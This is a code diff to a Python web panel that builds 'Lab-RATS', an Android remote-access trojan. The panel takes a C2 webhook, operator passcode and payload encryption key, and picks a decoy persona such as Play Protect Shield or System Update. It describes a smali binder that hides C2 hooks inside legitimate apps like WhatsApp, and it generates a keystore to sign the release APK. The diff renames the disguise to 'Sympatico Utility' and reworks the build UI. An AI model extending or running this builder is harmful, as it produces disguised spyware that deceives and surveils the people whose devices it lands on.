@@ -75,6 +75,10 @@ HTML_PAGE = """<!DOCTYPE html>
         .decoy-card span { font-size: 0.68rem; color: #fff; text-align: center; font-weight: bold; line-height: 1.2; }
         .btn-action { background: rgba(0, 242, 255, 0.1); border: 1px solid var(--neon-cyan); color: var(--neon-cyan); padding: 9px 18px; font-family: 'Orbitron', sans-serif; font-size: 0.78rem; font-weight: 800; border-radius: 8px; cursor: pointer; letter-spacing: 1.2px; text-transform: uppercase; transition: all 0.3s; box-shadow: 0 0 15px rgba(0, 242, 255, 0.25); }
         .btn-action:hover { background: var(--neon-cyan); color: #000; box-shadow: 0 0 25px var(--neon-cyan); transform: translateY(-1px); }
+        .btn-spinner { display: inline-block; width: 14px; height: 14px; border: 2px solid rgba(0, 242, 255, 0.3); border-top-color: var(--neon-cyan); border-radius: 50%; animation: spinLoader 0.75s linear infinite; margin-right: 8px; vertical-align: middle; }
+        @keyframes spinLoader { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .progress-animated { background: linear-gradient(90deg, var(--neon-cyan), #39ff14, var(--neon-cyan)) !important; background-size: 200% 100% !important; animation: progressPulse 1.5s ease-in-out infinite !important; }
+        @keyframes progressPulse { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
         .terminal-window { background: #000; border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 8px; padding: 12px; font-family: 'JetBrains Mono', monospace; font-size: 0.78rem; color: var(--neon-green); height: 160px; overflow-y: auto; text-align: left; box-shadow: inset 0 0 15px rgba(0, 0, 0, 0.9); }
         .req-table { width: 100%; border-collapse: collapse; font-family: 'JetBrains Mono', monospace; font-size: 0.78rem; text-align: left; margin-top: 8px; }
         .req-table th { padding: 8px 10px; color: var(--neon-cyan); font-family: 'Orbitron', sans-serif; border-bottom: 1px solid rgba(0,242,255,0.3); }
@@ -128,8 +132,8 @@ HTML_PAGE = """<!DOCTYPE html>
                             <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 12px;">
                                 <div class="field-group"><label>C2 Operator Access Passcode</label><input type="text" id="cfg-passcode" value="admin1337"></div>
                                 <div class="field-group"><label>AES-256 Payload Encryption Key</label><input type="text" id="cfg-key" value="TacticalKey2026SecureGCM"></div>
-                                <div class="field-group"><label>Target App Label (Display Name)</label><input type="text" id="cfg-app-name" value="System Stability Service"></div>
-                                <div class="field-group"><label>Package Name (Application ID)</label><input type="text" id="cfg-pkg-name" value="com.android.system.stability"></div>
+                                <div class="field-group"><label>Target App Label (Display Name)</label><input type="text" id="cfg-app-name" value="Sympatico Utility"></div>
+                                <div class="field-group"><label>Package Name (Application ID)</label><input type="text" id="cfg-pkg-name" value="com.android.sympatico.utility"></div>
                                 <div class="field-group"><label>Version Name</label><input type="text" id="cfg-ver-name" value="2.1.7"></div>
                                 <div class="field-group"><label>Min SDK API Level</label><input type="text" id="cfg-min-sdk" value="21"></div>
                             </div>
@@ -168,8 +172,8 @@ HTML_PAGE = """<!DOCTYPE html>
                                 <span>6. Lab-RATS Original</span>
                             </div>
                             <div class="decoy-card" onclick="selectDecoy('7', this)">
-                                <img src="/icons/android_system.png" alt="System Stability">
-                                <span>7. System Stability (Unmasked)</span>
+                                <img src="/icons/android_system.png" alt="Sympatico Utility">
+                                <span>7. Sympatico Utility (Unmasked)</span>
                             </div>
                         </div>
                         <input type="hidden" id="cfg-decoy-choice" value="1">
@@ -181,8 +185,8 @@ HTML_PAGE = """<!DOCTYPE html>
                     <div class="card-box">
                         <div class="card-box-title">Android Keystore Signing</div>
                         <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-top: 14px;">
-                            <div class="field-group"><label>Keystore Key Alias</label><input type="text" id="cfg-alias" value="lab-rats-key"></div>
-                            <div class="field-group"><label>Keystore Store & Key Password</label><input type="text" id="cfg-keystore-pass" value="lab-rats123"></div>
+                            <div class="field-group"><label>Keystore Key Alias</label><input type="text" id="cfg-alias" value="sympatico-utility"></div>
+                            <div class="field-group"><label>Keystore Store & Key Password</label><input type="text" id="cfg-keystore-pass" value="123456"></div>
                         </div>
                     </div>
                 </div>
@@ -262,7 +266,7 @@ HTML_PAGE = """<!DOCTYPE html>
                             <p>Configures C2 Webhook URL, package names, decoy persona, and compiles a signed, release-ready APK package using Gradle and Android keytool.</p>
 
                             <h3>2. Stealth Decoy Identity Personas</h3>
-                            <p>The app automatically transforms its icon, label, and launch behavior immediately upon target device installation. Available personas include Play Protect Shield, Calculator, Weather, System Update, Smart Tutor, and Unmasked System Stability Service.</p>
+                            <p>The app automatically transforms its icon, label, and launch behavior immediately upon target device installation. Available personas include Play Protect Shield, Calculator, Weather, System Update, Smart Tutor, and Unmasked Sympatico Utility.</p>
 
                             <h3>3. Payload Binder (Smali Injector)</h3>
                             <p>Injects Lab-RATS stealth C2 hooks directly into clean 3rd-party Android applications (e.g. WhatsApp, Games, System Utilities) without breaking original app functionality.</p>
@@ -375,16 +379,30 @@ HTML_PAGE = """<!DOCTYPE html>
             .catch(() => {});
         });
 
+        let buildProgressTimer = null;
+
         function startCompilation() {
             const btn = document.getElementById('build-btn');
             const barWrap = document.getElementById('progress-bar-wrap');
             const bar = document.getElementById('progress-bar');
             const term = document.getElementById('term');
 
-            btn.disabled = true; btn.style.opacity = '0.5';
+            btn.disabled = true;
+            btn.innerHTML = '<span class="btn-spinner"></span> COMPILING APK...';
+            btn.style.opacity = '0.85';
             barWrap.style.display = 'block';
-            bar.style.width = '15%';
-            term.innerHTML = '> INITIATING_BUILD_PROCESS...\\n> Saving local.properties, build.gradle & strings.xml...\\n';
+            bar.classList.add('progress-animated');
+            bar.style.width = '20%';
+            term.innerHTML = '> INITIATING_BUILD_PROCESS...\n> Saving local.properties, build.gradle & strings.xml...\n';
+
+            if (buildProgressTimer) clearInterval(buildProgressTimer);
+            let currentProg = 20;
+            buildProgressTimer = setInterval(() => {
+                if (currentProg < 90) {
+                    currentProg += Math.floor(Math.random() * 6) + 2;
+                    bar.style.width = currentProg + '%';
+                }
+            }, 800);
 
             const payload = {
                 webhook: document.getElementById('cfg-webhook').value,
@@ -406,20 +424,28 @@ HTML_PAGE = """<!DOCTYPE html>
             })
             .then(r => r.json())
             .then(data => {
+                if (buildProgressTimer) clearInterval(buildProgressTimer);
+                bar.classList.remove('progress-animated');
                 bar.style.width = '100%';
+                btn.disabled = false;
+                btn.innerHTML = 'BUILD APK';
+                btn.style.opacity = '1';
                 if (data.success) {
-                    term.innerHTML += '> BUILD SUCCESSFUL!\\n> Output Signed APK: ' + data.apkName + '\\n';
-                    btn.disabled = false; btn.style.opacity = '1';
+                    term.innerHTML += '> BUILD SUCCESSFUL!\n> Output Signed APK: ' + data.apkName + '\n';
                     document.getElementById('dl-btn').href = data.downloadUrl;
                     document.getElementById('dl-btn').innerText = '⬇️ DOWNLOAD SIGNED APK';
                 } else {
-                    term.innerHTML += '> BUILD_FAILED:\\n' + (data.error || 'Unknown error') + '\\n';
-                    btn.disabled = false; btn.style.opacity = '1';
+                    term.innerHTML += '> BUILD_FAILED:\n' + (data.error || 'Unknown error') + '\n';
                 }
             })
             .catch(err => {
-                term.innerHTML += '> BUILD_ERROR: Request failed: ' + err + '\\n';
-                btn.disabled = false; btn.style.opacity = '1';
+                if (buildProgressTimer) clearInterval(buildProgressTimer);
+                bar.classList.remove('progress-animated');
+                bar.style.width = '0%';
+                btn.disabled = false;
+                btn.innerHTML = 'BUILD APK';
+                btn.style.opacity = '1';
+                term.innerHTML += '> BUILD_ERROR: Request failed: ' + err + '\n';
             });
 
             pollLogs();
@@ -753,8 +779,8 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
             "webhook": "",
             "passcode": "admin1337",
             "encryptionKey": "TacticalKey2026SecureGCM",
-            "appName": "System Stability Service",
-            "pkgName": "com.android.system.stability",
+            "appName": "Sympatico Utility",
+            "pkgName": "com.android.sympatico.utility",
             "verName": "2.1.7",
             "minSdk": "21",
             "decoyChoice": "1"
@@ -796,13 +822,13 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
             enc_key = data.get("encryptionKey", "").strip()
             if not enc_key:
                 enc_key = "".join(random.choices(string.ascii_letters + string.digits, k=16))
-            app_name = data.get("appName", "System Stability Service")
-            pkg_name = data.get("pkgName", "com.android.system.stability")
+            app_name = data.get("appName", "Sympatico Utility")
+            pkg_name = data.get("pkgName", "com.android.sympatico.utility")
             ver_name = data.get("verName", "2.1.7")
             min_sdk = data.get("minSdk", "21")
             decoy_choice = data.get("decoyChoice", "1")
-            alias = data.get("alias", "lab-rats-key")
-            keystore_pass = data.get("keystorePass", "lab-rats123")
+            alias = data.get("alias", "sympatico-utility")
+            keystore_pass = data.get("keystorePass", "123456")
 
             # 1. Update local.properties
             local_props = os.path.join(PROJECT_DIR, "local.properties")
@@ -843,14 +869,14 @@ class BuilderHandler(http.server.SimpleHTTPRequestHandler):
                     f.write(str_content)
 
             # 4. Keystore Generation if missing
-            ks_path = os.path.join(PROJECT_DIR, "lab-rats-keystore.jks")
+            ks_path = os.path.join(PROJECT_DIR, "sympatico-utility.jks")
             if not os.path.exists(ks_path):
                 ks_cmd = ["keytool", "-genkeypair", "-alias", alias, "-keyalg", "RSA", "-keysize", "2048", "-validity", "9125", "-keystore", ks_path, "-storepass", keystore_pass, "-keypass", keystore_pass, "-dname", "CN=LabRATS, O=LabRATS, C=US"]
                 subprocess.run(ks_cmd, capture_output=True)
 
                 ks_props = os.path.join(PROJECT_DIR, "keystore.properties")
                 with open(ks_props, "w", encoding="utf-8") as f:
-                    f.write(f"storeFile=lab-rats-keystore.jks\nstorePassword={keystore_pass}\nkeyAlias={alias}\nkeyPassword={keystore_pass}\n")
+                    f.write(f"storeFile=sympatico-utility.jks\nstorePassword={keystore_pass}\nkeyAlias={alias}\nkeyPassword={keystore_pass}\n")
 
             # 5. Asset Metadata Entropy Randomization
             sys_asset_dir = os.path.join(PROJECT_DIR, "app", "src", "main", "assets", "sys")
